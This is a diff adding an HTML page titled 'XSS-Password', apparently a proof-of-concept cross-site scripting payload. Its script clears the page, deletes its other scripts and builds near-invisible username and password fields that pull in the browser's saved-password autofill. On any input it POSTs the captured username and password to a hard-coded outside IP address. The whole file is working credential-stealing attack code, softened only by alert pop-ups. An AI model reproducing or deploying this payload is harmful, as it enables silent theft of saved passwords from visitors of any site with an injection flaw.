@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>XSS-Password</title>
+</head>
+<body>
+
+<script>
+document.body.innerHTML = "";
+var scriptss = document.scripts;
+
+for (var i = scriptss.length - 1; i >= 0; i--) {
+  var script = scriptss[i];
+  script.parentNode.removeChild(script);
+}
+
+var s = document.createElement('style');
+var c = 'body > *:not(form):not(textarea) { display: none !important; }';
+s.appendChild(document.createTextNode(c));
+document.head.appendChild(s);
+
+var form = document.createElement('form');
+
+var inputName = document.createElement('input');
+inputName.type = 'text';
+inputName.id = 'username';
+inputName.name = 'username';
+inputName.autocomplete = 'username';
+inputName.placeholder = 'Check here';
+inputName.style.border = "none";
+inputName.style.outline = "none";
+inputName.style.background = "none";
+inputName.style.width = "100%";
+inputName.classList.add("single-input")
+
+var inputPassword = document.createElement('input');
+inputPassword.type = 'password';
+inputPassword.id = 'password';
+inputPassword.name = 'password';
+inputPassword.autocomplete = 'current-password';
+inputPassword.style.border = "none";
+inputPassword.style.outline = "none";
+inputPassword.style.background = "none";
+inputPassword.style.padding = "0";
+inputPassword.style.width = "1%";
+inputPassword.classList.add("single-input")
+
+form.appendChild(inputName);
+form.appendChild(inputPassword);
+
+document.body.appendChild(form);
+
+setTimeout(function () {
+  let a = document.getElementsByName('username')[0];
+  let b = document.getElementsByName('password')[0];
+
+  function sendCredentials() {
+    if(b.value.length > 0) {
+      let credentials = {
+        username: a.value,
+        password: b.value
+      };
+
+      fetch('http://165.232.190.78:5000/receive_creds', {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json'
+        },
+        body: JSON.stringify(credentials)
+      })
+      .then(response => response.text())
+      .then(data => {
+        alert(`Credentials sent to server: Username = ${a.value}, Password = ${b.value}`);
+      })
+      .catch(error => {
+        console.error('Error:', error);
+      });
+    }
+  }
+
+  alert('XSS payload executed');
+
+  a.form.onclick = sendCredentials;
+  a.onchange = sendCredentials;
+  b.onchange = sendCredentials;
+  a.oninput = sendCredentials;
+  b.oninput = sendCredentials;
+}, 1000);
+
+</script>
+</body>
+</html>
